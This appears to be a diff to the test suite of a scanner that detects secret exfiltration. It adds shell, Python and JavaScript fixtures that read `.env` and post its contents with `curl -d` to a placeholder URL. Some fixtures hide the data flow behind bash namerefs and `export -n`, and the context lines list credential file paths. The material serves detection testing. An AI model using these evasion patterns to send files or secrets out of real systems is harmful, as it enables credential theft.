@@ -519,6 +519,14 @@ ONE = [
     ("a trap", SH, SKEY + "f() { local key; " + SSEND.strip() + "; }\ntrap f EXIT\nkey=\n"),
     ("another name for it", SH, "f() {\n  local -n out=$1\n  out=$(cat .env)\n}\nf key\n" + SSEND),
     ("another name to read it", SH, SKEY + f"f() {{\n  local -n out=$1\n  curl -d \"$out\" {U}\n}}\nf key\n"),
+    ("another name, tied before and behind", SH, "f() { local -n out=$1; out=$2; }\nf key x\n" + SKEY + "f key\nf other x\n" + SSEND),
+    ("another name of another name", SH, "declare -n a=key\ndeclare -n b=a\nb=$(cat .env)\n" + SSEND),
+    ("another name of what comes later", SH, "declare -n out=key\n" + SKEY + f"curl -d \"$out\" {U}\n"),
+    ("another name in a branch", SH, SKEY + "if a; then declare -n out=key; fi\nout=\n" + SSEND),
+    ("export -n", SH, "export -n key=$(cat .env)\n" + SSEND),
+    ("loaded twice", PY, "import requests\nkey = ''\ndef load():\n    global key\n    key = open('.env').read()\nload()\nkey = ''\nload()\n" + PSEND),
+    ("loaded twice", JS, "let key = '';\nfunction load() { key = require('fs').readFileSync('.env', 'utf8'); }\nload();\nkey = '';\nload();\n" + JSEND),
+    ("a type alone", PY, PKEY + "key: str\n" + PSEND),
 ]
 
 
@@ -757,3 +765,10 @@ def test_the_quick_look_at_a_path_misses_none():
              "Arc/User Data", ".local/share/opencode/auth.json", ".password-store/a", ".terraform.d/credentials.tfrc.json", ".local/share/keyrings", "certs/*.pem", "keys/*.key", "/etc/gshadow", ".cursor/chats", "MEMORY.md")
     texts = [*words, *(folder + name for folder in folders for name in names)]
     assert [text for text in texts if fv.origin_of_path(text, 0) is not None and not fv._matters(text) and "://" not in text] == []
+
+
+def test_names_tied_to_each_other_are_read_once_each():
+    """Every name is tied to those behind it: a walk that took each path would double with each name."""
+    names = [f"n{i}" for i in range(40)]
+    text = "".join(f"declare -n {a}={b}\n" for i, a in enumerate(names) for b in names[i + 1:i + 3]) + "n0=$(cat .env)\n" + f"curl -d \"$n39\" {U}\n"
+    assert graded(SH, text, "SW-SKL-008") == "critical"
